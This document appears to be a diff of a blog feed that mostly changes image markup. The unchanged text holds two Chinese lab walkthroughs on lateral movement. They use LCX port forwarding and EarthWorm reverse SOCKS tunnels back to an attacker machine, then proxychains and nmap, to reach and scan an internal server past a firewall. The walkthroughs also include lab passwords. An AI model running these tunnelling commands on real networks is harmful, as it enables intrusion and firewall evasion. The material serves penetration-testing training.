 <p>输入【test】的用户，密码为【Admin@123.】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b41d00d7ab1c.webp">
-        <img src="/images/security/sec-b41d00d7ab1c.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 34"
-             
-             loading="lazy" decoding="async" width="775" height="571"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b41d00d7ab1c.webp">
+    <img src="/images/security/sec-b41d00d7ab1c.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 34"
+         
+         loading="lazy" decoding="async" width="775" height="571"/>
+</a>
 </p>
 <p>等待连接，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-6fc060ea31bf.webp">
-        <img src="/images/security/sec-6fc060ea31bf.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 35"
-             
-             loading="lazy" decoding="async" width="841" height="304"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-6fc060ea31bf.webp">
+    <img src="/images/security/sec-6fc060ea31bf.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 35"
+         
+         loading="lazy" decoding="async" width="841" height="304"/>
+</a>
 </p>
 <p>进入远程桌面窗口，关闭服务器管理器窗口，复制【工具】文件夹的【lcx.exe】文件到目标远程的桌面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-315ece7ebab7.webp">
-        <img src="/images/security/sec-315ece7ebab7.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 36"
-             
-             loading="lazy" decoding="async" width="1365" height="1090"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-315ece7ebab7.webp">
+    <img src="/images/security/sec-315ece7ebab7.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 36"
+         
+         loading="lazy" decoding="async" width="1365" height="1090"/>
+</a>
 </p>
 <p>输入命令并按回车，使用lcx端口转发工具由202.1.10.34服务器转发来自内网的10.0.18.22服务器的1111端口，转发至攻击机2-Windows的本地3333端口，完成后关闭远程窗口，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -512,74 +440,60 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">lcx.exe –slave 67.220.91.68 3333 10.0.18.22 1111
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-ee6b4eebd12b.webp">
-        <img src="/images/security/sec-ee6b4eebd12b.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 37"
-             
-             loading="lazy" decoding="async" width="1150" height="288"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-ee6b4eebd12b.webp">
+    <img src="/images/security/sec-ee6b4eebd12b.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 37"
+         
+         loading="lazy" decoding="async" width="1150" height="288"/>
+</a>
 </p>
 <p>再次双击打开桌面上的远程桌面，单击【显示选项】按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-08647aa360af.webp">
-        <img src="/images/security/sec-08647aa360af.webp"
-             alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 38"
-             
-             loading="lazy" decoding="async" width="549" height="372"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-08647aa360af.webp">
+    <img src="/images/security/sec-08647aa360af.webp"
+         alt="LCX 端口转发：4.使用LCX工具在门户网站1开启端口转发 配图 38"
+         
+         loading="lazy" decoding="async" width="549" height="372"/>
+</a>
 </p>
 <h3 id="5远程本地端口4444成功登录并绕过防火墙限制">5.远程本地端口4444，成功登录并绕过防火墙限制</h3><p>分别在计算机配置【127.0.0.1:4444】,用户名为【xiaowang@zhida.com】，完成后按回车，进入输入密码窗口，远程本地端口4444即远程目标内网10.0.18.22服务器，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-16c1efb27dd1.webp">
-        <img src="/images/security/sec-16c1efb27dd1.webp"
-             alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 39"
-             
-             loading="lazy" decoding="async" width="802" height="1038"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-16c1efb27dd1.webp">
+    <img src="/images/security/sec-16c1efb27dd1.webp"
+         alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 39"
+         
+         loading="lazy" decoding="async" width="802" height="1038"/>
+</a>
 </p>
 <p>弹出密码窗口，输入【Xw@A0107.】并按回车，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-a1b0e7777d19.webp">
-        <img src="/images/security/sec-a1b0e7777d19.webp"
-             alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 40"
-             
-             loading="lazy" decoding="async" width="450" height="335"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-a1b0e7777d19.webp">
+    <img src="/images/security/sec-a1b0e7777d19.webp"
+         alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 40"
+         
+         loading="lazy" decoding="async" width="450" height="335"/>
+</a>
 </p>
 <p>等待目标远程连接，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-fd7608d8eccd.webp">
-        <img src="/images/security/sec-fd7608d8eccd.webp"
-             alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 41"
-             
-             loading="lazy" decoding="async" width="518" height="178"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-fd7608d8eccd.webp">
+    <img src="/images/security/sec-fd7608d8eccd.webp"
+         alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 41"
+         
+         loading="lazy" decoding="async" width="518" height="178"/>
+</a>
 </p>
 <p>弹出窗口后，单击【是】按钮，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-67e488a8fa33.webp">
-        <img src="/images/security/sec-67e488a8fa33.webp"
-             alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 42"
-             
-             loading="lazy" decoding="async" width="481" height="541"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-67e488a8fa33.webp">
+    <img src="/images/security/sec-67e488a8fa33.webp"
+         alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 42"
+         
+         loading="lazy" decoding="async" width="481" height="541"/>
+</a>
 </p>
 <p>弹出内网10.0.18.22服务器窗口界面，成功登录内网机器，绕过防火墙限制，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9970fff832c2.webp">
-        <img src="/images/security/sec-9970fff832c2.webp"
-             alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 43"
-             
-             loading="lazy" decoding="async" width="544" height="459"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9970fff832c2.webp">
+    <img src="/images/security/sec-9970fff832c2.webp"
+         alt="LCX 端口转发：5.远程本地端口4444，成功登录并绕过防火墙限制 配图 43"
+         
+         loading="lazy" decoding="async" width="544" height="459"/>
+</a>
 </p>
 <h2 id="实验结论">【实验结论】</h2><p>通过上述操作，使用lcx转发内网服务器的3389端口至本地端口1111，再由攻击机2-Windows使用lcx监听本地4444，同时使用lcx在门户网站1的服务器上做转发内网服务器的1111端口到攻击机2-Windows的3333端口，经过多层的端口转发，成功登录本地的4444端口连接远程内网服务器，了解并掌握端口转发在内网渗透过程的原理与使用，符合实验预期。</p>
 ]]></content:encoded>
@@ -598,37 +512,31 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <li>交换机/路由：交换机 4台；路由器 1台；</li>
 <li>软件：EarthWorm；</li>
 </ul>
-<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2b4effa65511.webp">
-        <img src="/images/security/sec-2b4effa65511.webp"
-             alt="EarthWorm 隧道代理：【实验拓扑】 配图 1"
-             
-             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
-    </a>
-</div>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2b4effa65511.webp">
+    <img src="/images/security/sec-2b4effa65511.webp"
+         alt="EarthWorm 隧道代理：【实验拓扑】 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+</a>
 </p>
 <h2 id="实验预期">【实验预期】</h2><p>1.在Windows做反向隧道代理进行横向渗透。
 2.在Linux做反向隧道代理进行横向渗透。
 3.搜索关于内网主机的相关信息并爆破口令。</p>
 <h2 id="实验步骤">【实验步骤】</h2><h3 id="1信息收集">1.信息收集</h3><h4 id="1登录攻击机1-kali-linux">（1）登录攻击机1-kali Linux</h4><p>单击上方菜单栏中的【环境申请】按钮启动实验拓扑，选择拓扑图中左上方的【攻击机1-kali Linux】，按右键，在弹出的菜单中选择【控制台】，输入用户名密码root/com.1234，登录【攻击机1-kali Linux】界面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2b4effa65511.webp">
-        <img src="/images/security/sec-2b4effa65511.webp"
-             alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 2"
-             
-             loading="lazy" decoding="async" width="1052" height="712"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2b4effa65511.webp">
+    <img src="/images/security/sec-2b4effa65511.webp"
+         alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 2"
+         
+         loading="lazy" decoding="async" width="1052" height="712"/>
+</a>
 </p>
 <p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-83e370e07888.webp">
-        <img src="/images/security/sec-83e370e07888.webp"
-             alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 3"
-             
-             loading="lazy" decoding="async" width="216" height="382"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-83e370e07888.webp">
+    <img src="/images/security/sec-83e370e07888.webp"
+         alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 3"
+         
+         loading="lazy" decoding="async" width="216" height="382"/>
+</a>
 </p>
 <p>输入以下命令并按回车，使用rdesktop命令远程目标服务器，并开启Kali Linux本机的共享目录，共享目录在根目录下的tools文件夹，最后使用800x600的分辨率，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -639,27 +547,23 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">rdesktop</span> <span class="o">-</span><span class="n">u</span> <span class="n">test</span> <span class="o">-</span><span class="n">p</span> <span class="n">Admin</span><span class="err">@</span><span class="mf">123.</span> <span class="mf">202.1</span><span class="o">.</span><span class="mf">10.34</span> <span class="o">-</span><span class="n">r</span> <span class="n">disk</span><span class="p">:</span><span class="n">h</span><span class="o">=/</span><span class="n">tools</span> <span class="o">-</span><span class="n">g</span> <span class="mi">800</span><span class="n">x600</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-af8ac4264161.webp">
-        <img src="/images/security/sec-af8ac4264161.webp"
-             alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 4"
-             
-             loading="lazy" decoding="async" width="943" height="738"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-af8ac4264161.webp">
+    <img src="/images/security/sec-af8ac4264161.webp"
+         alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 4"
+         
+         loading="lazy" decoding="async" width="943" height="738"/>
+</a>
 </p>
 <blockquote>
 <p>注：由第六单元的子任务6.1.1添加用户，用户名为【test】，密码为【Admin@123.】。</p>
 </blockquote>
 <p>当显示【Do you trust this certificate （yes/no）?】，输入yes并按回车，弹出目标服务器的远程桌面窗口，等待用户相关配置，至到进入桌面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-66f204210755.webp">
-        <img src="/images/security/sec-66f204210755.webp"
-             alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 5"
-             
-             loading="lazy" decoding="async" width="843" height="438"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-66f204210755.webp">
+    <img src="/images/security/sec-66f204210755.webp"
+         alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 5"
+         
+         loading="lazy" decoding="async" width="843" height="438"/>
+</a>
 </p>
 <p>关闭该窗口，再次输入以下命令并按回车，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -670,56 +574,46 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">rdesktop</span> <span class="o">-</span><span class="n">u</span> <span class="n">test</span> <span class="o">-</span><span class="n">p</span> <span class="n">Admin</span><span class="err">@</span><span class="mf">123.</span> <span class="mf">202.1</span><span class="o">.</span><span class="mf">10.34</span> <span class="o">-</span><span class="n">r</span> <span class="n">disk</span><span class="p">:</span><span class="n">h</span><span class="o">=/</span><span class="n">tools</span> <span class="o">-</span><span class="n">g</span> <span class="mi">800</span><span class="n">x600</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3a8fd9a33e8e.webp">
-        <img src="/images/security/sec-3a8fd9a33e8e.webp"
-             alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 6"
-             
-             loading="lazy" decoding="async" width="942" height="736"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3a8fd9a33e8e.webp">
+    <img src="/images/security/sec-3a8fd9a33e8e.webp"
+         alt="EarthWorm 隧道代理：（1）登录攻击机1-kali Linux 配图 6"
+         
+         loading="lazy" decoding="async" width="942" height="736"/>
+</a>
 </p>
 <blockquote>
 <p>注：此步骤重新刷新kali linux 共享到目标主机的连接。</p>
 </blockquote>
 <h4 id="2发现1001822地址">（2）发现10.0.18.22地址</h4><p>单击任务栏上的【Windows 资源管理器】，依次双击【计算机】→【本地磁盘 C】，发现10.0.18.22快捷链接，双击【10.0.18.22】图标的文件，由此可发现10.0.18.22是个可疑的地址，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f1ec82a7813f.webp">
-        <img src="/images/security/sec-f1ec82a7813f.webp"
-             alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 7"
-             
-             loading="lazy" decoding="async" width="775" height="552"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f1ec82a7813f.webp">
+    <img src="/images/security/sec-f1ec82a7813f.webp"
+         alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 7"
+         
+         loading="lazy" decoding="async" width="775" height="552"/>
+</a>
 
-<div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-958db839bb2c.webp">
-        <img src="/images/security/sec-958db839bb2c.webp"
-             alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 8"
-             
-             loading="lazy" decoding="async" width="527" height="400"/>
-    </a>
-</div>
+<a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-958db839bb2c.webp">
+    <img src="/images/security/sec-958db839bb2c.webp"
+         alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 8"
+         
+         loading="lazy" decoding="async" width="527" height="400"/>
+</a>
 </p>
 <p>在桌面shift+右键，弹出菜单后选择【在此处打开命令提示符】，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3f61259f4d81.webp">
-        <img src="/images/security/sec-3f61259f4d81.webp"
-             alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 9"
-             
-             loading="lazy" decoding="async" width="249" height="227"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3f61259f4d81.webp">
+    <img src="/images/security/sec-3f61259f4d81.webp"
+         alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 9"
+         
+         loading="lazy" decoding="async" width="249" height="227"/>
+</a>
 </p>
 <p>使用ping命令尝试去ping这个内网地址，结果发现是可以ping通，该设备是存活的状态，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-2ebc3274a9e0.webp">
-        <img src="/images/security/sec-2ebc3274a9e0.webp"
-             alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 10"
-             
-             loading="lazy" decoding="async" width="555" height="325"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-2ebc3274a9e0.webp">
+    <img src="/images/security/sec-2ebc3274a9e0.webp"
+         alt="EarthWorm 隧道代理：（2）发现10.0.18.22地址 配图 10"
+         
+         loading="lazy" decoding="async" width="555" height="325"/>
+</a>
 </p>
 <blockquote>
 <p>注：由于10.0.18.22是内网地址，外部攻击机无法直接去连接该内网地址，需通过隧道代理，代理到攻击机，才可进行下一步的渗透。</p>
@@ -733,54 +627,44 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="o">/</span><span class="n">tools</span><span class="o">/</span><span class="n">ew</span> <span class="o">-</span><span class="n">s</span> <span class="n">rcsocks</span> <span class="o">-</span><span class="n">l</span> <span class="mi">1080</span> <span class="o">-</span><span class="n">e</span> <span class="mi">8080</span> <span class="o">&amp;</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-606a21392bb8.webp">
-        <img src="/images/security/sec-606a21392bb8.webp"
-             alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 11"
-             
-             loading="lazy" decoding="async" width="518" height="138"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-606a21392bb8.webp">
+    <img src="/images/security/sec-606a21392bb8.webp"
+         alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 11"
+         
+         loading="lazy" decoding="async" width="518" height="138"/>
+</a>
 </p>
 <p>使用vim命令创建并编辑/etc/proxychians4.conf文件，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b1e00dddedb3.webp">
-        <img src="/images/security/sec-b1e00dddedb3.webp"
-             alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 12"
-             
-             loading="lazy" decoding="async" width="328" height="48"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b1e00dddedb3.webp">
+    <img src="/images/security/sec-b1e00dddedb3.webp"
+         alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 12"
+         
+         loading="lazy" decoding="async" width="328" height="48"/>
+</a>
 </p>
 <p>按【i】键启用编辑模式，查看proxychians4.conf文件末尾处是否为socks5代理本地127.0.0.1的1080端口，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-22c0203318f4.webp">
-        <img src="/images/security/sec-22c0203318f4.webp"
-             alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 13"
-             
-             loading="lazy" decoding="async" width="261" height="108"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-22c0203318f4.webp">
+    <img src="/images/security/sec-22c0203318f4.webp"
+         alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 13"
+         
+         loading="lazy" decoding="async" width="261" height="108"/>
+</a>
 </p>
 <p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
-        <img src="/images/security/sec-7f8e5a063cb7.webp"
-             alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 14"
-             
-             loading="lazy" decoding="async" width="66" height="31"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
+    <img src="/images/security/sec-7f8e5a063cb7.webp"
+         alt="EarthWorm 隧道代理：（1）本地1080与8080做端口转发 配图 14"
+         
+         loading="lazy" decoding="async" width="66" height="31"/>
+</a>
 </p>
 <h4 id="2上传earthworm的windows版">（2）上传EarthWorm的Windows版</h4><p>回到远程桌面窗口，依次双击【计算机】→【kali上的h系统文件夹】，进入Kali Linux本机的共享目录，并复制【ew.exe】到桌面，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3aaee73b6c57.webp">
-        <img src="/images/security/sec-3aaee73b6c57.webp"
-             alt="EarthWorm 隧道代理：（2）上传EarthWorm的Windows版 配图 15"
-             
-             loading="lazy" decoding="async" width="884" height="440"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3aaee73b6c57.webp">
+    <img src="/images/security/sec-3aaee73b6c57.webp"
+         alt="EarthWorm 隧道代理：（2）上传EarthWorm的Windows版 配图 15"
+         
+         loading="lazy" decoding="async" width="884" height="440"/>
+</a>
 </p>
 <h4 id="3执行反向代理">（3）执行反向代理</h4><p>再次新建命令提示符窗口，输入以下命令并按回车，使用EarthWorm工具做socks代理连接攻击机1-kali Linux的端口8080，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -791,14 +675,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">ew  -s rssocks -d 67.220.91.30 -e 8080
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-9b424c1c7f9d.webp">
-        <img src="/images/security/sec-9b424c1c7f9d.webp"
-             alt="EarthWorm 隧道代理：（3）执行反向代理 配图 16"
-             
-             loading="lazy" decoding="async" width="588" height="70"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-9b424c1c7f9d.webp">
+    <img src="/images/security/sec-9b424c1c7f9d.webp"
+         alt="EarthWorm 隧道代理：（3）执行反向代理 配图 16"
+         
+         loading="lazy" decoding="async" width="588" height="70"/>
+</a>
 </p>
 <h4 id="4通过隧道代理使用nmap扫描内网地址">（4）通过隧道代理使用NMAP扫描内网地址</h4><p>回到【攻击机1-kali Linux】界面，新建终端输入以下命令并按回车，使用proxychians代理nmap工具绕过防火墙ICMP限制，并扫描指定范围的端口，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -809,14 +691,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">proxychains nmap -Pn -sT -p 21,22,23,25,80，135,139,445,3306,3389 10.0.18.22
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-f516062c4907.webp">
-        <img src="/images/security/sec-f516062c4907.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 17"
-             
-             loading="lazy" decoding="async" width="904" height="135"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-f516062c4907.webp">
+    <img src="/images/security/sec-f516062c4907.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 17"
+         
+         loading="lazy" decoding="async" width="904" height="135"/>
+</a>
 </p>
 <blockquote>
 <p>注：需等待几分钟，因隧道代理减缓了nmap的扫描速度。
@@ -825,14 +705,12 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 -p=指定端口范围</p>
 </blockquote>
 <p>得出结果10.0.18.22存在端口有139、139、445三个端口，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-44fe8efffaee.webp">
-        <img src="/images/security/sec-44fe8efffaee.webp"
-             alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 18"
-             
-             loading="lazy" decoding="async" width="932" height="504"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-44fe8efffaee.webp">
+    <img src="/images/security/sec-44fe8efffaee.webp"
+         alt="EarthWorm 隧道代理：（4）通过隧道代理使用NMAP扫描内网地址 配图 18"
+         
+         loading="lazy" decoding="async" width="932" height="504"/>
+</a>
 </p>
 <h3 id="3linux隧道代理">3.Linux隧道代理</h3><h4 id="1本地1088与8088做端口转发">（1）本地1088与8088做端口转发</h4><p>输入以下命令并按回车，使用EarthWorm工具开启socks5代理由本地端口1088与8088做端口转发，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -843,24 +721,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="o">/</span><span class="n">tools</span><span class="o">/</span><span class="n">ew</span> <span class="o">-</span><span class="n">s</span> <span class="n">rcsocks</span> <span class="o">-</span><span class="n">l</span> <span class="mi">1088</span> <span class="o">-</span><span class="n">e</span> <span class="mi">8088</span> <span class="o">&amp;</span>
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-3513cadd52a1.webp">
-        <img src="/images/security/sec-3513cadd52a1.webp"
-             alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 19"
-             
-             loading="lazy" decoding="async" width="518" height="134"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-3513cadd52a1.webp">
+    <img src="/images/security/sec-3513cadd52a1.webp"
+         alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 19"
+         
+         loading="lazy" decoding="async" width="518" height="134"/>
+</a>
 </p>
 <p>使用vim命令创建并编辑/etc/proxychians4.conf文件，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-b1e00dddedb3.webp">
-        <img src="/images/security/sec-b1e00dddedb3.webp"
-             alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 20"
-             
-             loading="lazy" decoding="async" width="328" height="48"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-b1e00dddedb3.webp">
+    <img src="/images/security/sec-b1e00dddedb3.webp"
+         alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 20"
+         
+         loading="lazy" decoding="async" width="328" height="48"/>
+</a>
 </p>
 <p>按【i】键启用编辑模式，在proxychians4.conf文件末尾处修改以下内容，使用socks5代理本地127.0.0.1的1088端口，如下图所示。</p>
 <div class="highlight"><div class="chroma">
@@ -871,24 +745,20 @@ srvany.exe和lcx.exe，必须是同级目录才能安装并启动自定义服务
 <pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">socks5 127.0.0.1 1088
 </span></span></code></pre></td></tr></table>
 </div>
-</div><p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-06a74f60c645.webp">
-        <img src="/images/security/sec-06a74f60c645.webp"
-             alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 21"
-             
-             loading="lazy" decoding="async" width="318" height="111"/>
-    </a>
-</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-06a74f60c645.webp">
+    <img src="/images/security/sec-06a74f60c645.webp"
+         alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 21"
+         
+         loading="lazy" decoding="async" width="318" height="111"/>
+</a>
 </p>
 <p>编辑完成后，按下【Esc】键，退出编辑模式，输入 【:wq!】 命令并按下回车键，保存并退出文件编辑模式，如下图所示。</p>
-<p><div class="post-img-view">
-    <a data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
-        <img src="/images/security/sec-7f8e5a063cb7.webp"
-             alt="EarthWorm 隧道代理：（1）本地1088与8088做端口转发 配图 22"
-             
-             loading="lazy" decoding="async" width="66" height="31"/>
-    </a>
-</div>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/security/sec-7f8e5a063cb7.webp">
+    <img src="/images/security/sec-7f8e5a063cb7.webp"
